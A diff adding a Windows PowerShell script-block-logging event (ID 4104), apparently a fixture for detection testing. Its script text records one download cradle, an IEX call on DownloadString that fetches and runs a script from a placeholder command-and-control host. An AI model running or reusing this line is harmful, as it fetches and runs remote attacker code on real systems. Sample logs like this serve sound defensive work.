@@ -1,0 +1,25 @@
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-PowerShell" Guid="{a0c1853b-5c40-4b15-8766-3cf1c58f985a}" />
+    <EventID>4104</EventID>
+    <Version>1</Version>
+    <Level>5</Level>
+    <Task>2</Task>
+    <Opcode>15</Opcode>
+    <Keywords>0x0</Keywords>
+    <TimeCreated SystemTime="2026-12-15T09:14:04.0000000Z" />
+    <EventRecordID>3301</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="6812" ThreadID="7716" />
+    <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+    <Computer>WS-FIN-07.corp.example</Computer>
+    <Security UserID="S-1-5-21-1004336348-1177238915-682003330-1104" />
+  </System>
+  <EventData>
+    <Data Name="MessageNumber">1</Data>
+    <Data Name="MessageTotal">1</Data>
+    <Data Name="ScriptBlockText">IEX (New-Object Net.WebClient).DownloadString('https://c2.badcdn.example/a.ps1')</Data>
+    <Data Name="ScriptBlockId">5b1b2c3d-0000-4a4a-9b9b-0123456789ab</Data>
+    <Data Name="Path"></Data>
+  </EventData>
+</Event>
